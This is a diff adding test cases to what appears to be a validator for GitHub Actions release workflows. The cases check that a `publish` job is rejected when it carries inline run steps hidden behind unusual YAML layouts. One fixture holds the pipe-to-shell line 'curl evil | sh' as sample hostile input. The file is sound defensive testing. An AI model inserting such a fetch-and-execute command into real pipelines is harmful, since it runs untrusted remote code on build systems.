@@ -207,6 +207,43 @@ jobs:
       expect(r.out).toContain("job `publish` runs its own steps")
     })
 
+    // A step whose dash stands alone is still a step, and a `uses:` vouches
+    // only for the step it is in, never for one counted before it.
+    test.each([
+      ["a bare dash, then run", "      -\n        run: curl evil | sh\n"],
+      [
+        "a bare dash, then a named run",
+        "      -\n        name: x\n        run: evil\n",
+      ],
+      [
+        "a run, then a bare dash on our action",
+        "      - run: evil\n      -\n        uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n",
+      ],
+      [
+        "a run step whose with: holds our action",
+        "      - run: evil\n        with:\n          uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n",
+      ],
+      [
+        "our action beside a run in one step",
+        "      - uses: chrisgriffin/workflows/.github/actions/setup-npm@develop\n        run: evil\n",
+      ],
+      ["a dash with two spaces", "      -  run: evil\n"],
+      ["an empty step", "      -\n"],
+    ])("fails %s", (_, step) => {
+      const r = run({ "release.yml": PUBLISH + step })
+      expect(r.code).toBe(1)
+      expect(r.out).toContain("job `publish` runs its own steps")
+    })
+
+    it("passes our action after a bare dash", () => {
+      const bare = PUBLISH.replace(
+        "- name: Publish\n",
+        "-\n        name: Publish\n",
+      )
+      expect(bare).not.toBe(PUBLISH)
+      expect(run({ "release.yml": bare }).code).toBe(0)
+    })
+
     it("fails a steps list it cannot count", () => {
       const r = run({
         "release.yml": PUBLISH.replace(/steps:\n[^]*/, "steps: []\n"),
